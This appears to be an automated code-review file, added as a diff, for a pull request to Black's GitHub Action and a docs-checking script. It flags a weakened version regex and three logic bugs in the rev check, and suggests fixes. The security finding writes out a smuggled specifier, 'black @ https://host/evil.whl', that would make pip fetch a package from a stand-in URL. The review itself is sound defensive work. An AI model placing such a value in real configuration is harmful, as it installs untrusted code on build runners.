@@ -1,0 +1,77 @@
+review:
+  estimated_effort_to_review_[1-5]: 2
+  relevant_tests: |
+    No
+  key_issues_to_review:
+    - relevant_file: |
+        action/main.py
+      issue_header: |
+        Weakened Validation
+      issue_content: |
+        The new `BLACK_VERSION_RE` accepts anything after `black` that starts with a character outside letters, digits, `.`, `_` and `-`. It no longer checks that the captured text is a list of PEP 440 version specifiers. Entries such as `black @ https://host/evil.whl` or `black; python_version > "3"` now match. The match is presumably used as the version specifier for the `pip install` of Black. That would let an untrusted `pyproject.toml` or `version` input install an arbitrary package from a URL instead of Black from the index. The impact is limited to setups where that input is not trusted, for example a fork PR run in a privileged workflow. Trailing whitespace is also now captured in the group, where the old pattern stripped it.
+      start_line: 20
+      end_line: 20
+      existing_code: |
+        BLACK_VERSION_RE = re.compile(r"^black([^A-Z0-9._-]+.*)$", re.IGNORECASE)
+      improved_code: |
+        BLACK_VERSION_RE = re.compile(
+            r"^black((?:\s*(?:~=|==|!=|<=|>=|<|>|===)\s*[A-Za-z0-9*+._-]+)"
+            r"(?:\s*,\s*(?:~=|==|!=|<=|>=|<|>|===)\s*[A-Za-z0-9*+._-]+)*)\s*$",
+            re.IGNORECASE,
+        )
+    - relevant_file: |
+        scripts/check_pre_commit_rev_in_example.py
+      issue_header: |
+        Possible Bug
+      issue_content: |
+        When a `language-yaml` code block does not parse to a dict (for example an empty block, a list, or a scalar), the function returns. Every later YAML block in the file is then skipped without being checked, and the script exits 0. A non-matching block that appears before the pre-commit example makes the stale-`rev` check pass silently. The loop should move on to the next block instead of leaving the function.
+      start_line: 36
+      end_line: 37
+      existing_code: |
+        if not isinstance(parsed, dict):
+            return
+      improved_code: |
+        if not isinstance(parsed, dict):
+            continue
+    - relevant_file: |
+        scripts/check_pre_commit_rev_in_example.py
+      issue_header: |
+        Possible Bug
+      issue_content: |
+        `parsed["repos"][0]["rev"]` makes two assumptions. The old code looped over every entry in `repos`, but this checks only the first one. A stale `rev` on a later repo, or a first repo that is not Black, is now checked wrongly or missed. Any dict-shaped YAML block without a `repos` key, such as a workflow or config snippet in the docs, raises `KeyError` and fails the hook with a traceback. The `isinstance(parsed, dict)` guard above suggests other YAML blocks are expected. This now runs on the Jupyter guide as well. Iterating over `parsed.get("repos", [])` restores the previous per-repo behaviour and avoids the crash.
+      start_line: 38
+      end_line: 44
+      existing_code: |
+        pre_commit_rev = parsed["repos"][0]["rev"]
+        if not pre_commit_rev == latest_tag:
+            print(
+                f"Please set the rev in ``{filename}`` to be the latest one.\n"
+                f"Expected {latest_tag}, got {pre_commit_rev}.\n"
+            )
+            sys.exit(1)
+      improved_code: |
+        for repo in parsed.get("repos", []):
+            pre_commit_rev = repo["rev"]
+            if not pre_commit_rev == latest_tag:
+                print(
+                    f"Please set the rev in ``{filename}`` to be the latest one.\n"
+                    f"Expected {latest_tag}, got {pre_commit_rev}.\n"
+                )
+                sys.exit(1)
+    - relevant_file: |
+        scripts/check_pre_commit_rev_in_example.py
+      issue_header: |
+        Silent Pass
+      issue_content: |
+        The old code called `find(...)` and read `.string` on the result. If the YAML example was missing or renamed, it raised and the hook failed. `find_all` returns an empty list in that case, so the loop never runs and the script exits 0 without checking anything. This matters most for the newly added `using_black_with_jupyter_notebooks.md` check. If its example block is removed or changed to a different fence language, the rev check silently stops working. The impact is limited to a docs-consistency hook.
+      start_line: 32
+      end_line: 32
+      existing_code: |
+        codeblocks = source_version_control_soup.find_all(class_="language-yaml")
+      improved_code: |
+        codeblocks = source_version_control_soup.find_all(class_="language-yaml")
+        if not codeblocks:
+            print(f"No yaml code block found in ``{filename}``.")
+            sys.exit(1)
+  security_concerns: |
+    Input validation weakened: the relaxed `BLACK_VERSION_RE` in `action/main.py` no longer restricts the captured text to version specifiers. If that text is appended to `black` and passed to `pip install`, a `pyproject.toml` entry or `version` input such as `black @ https://host/evil.whl` would install an arbitrary package from a URL on the runner. This is only exploitable where the project file or the input is attacker-controlled, for example fork PRs in privileged workflows.
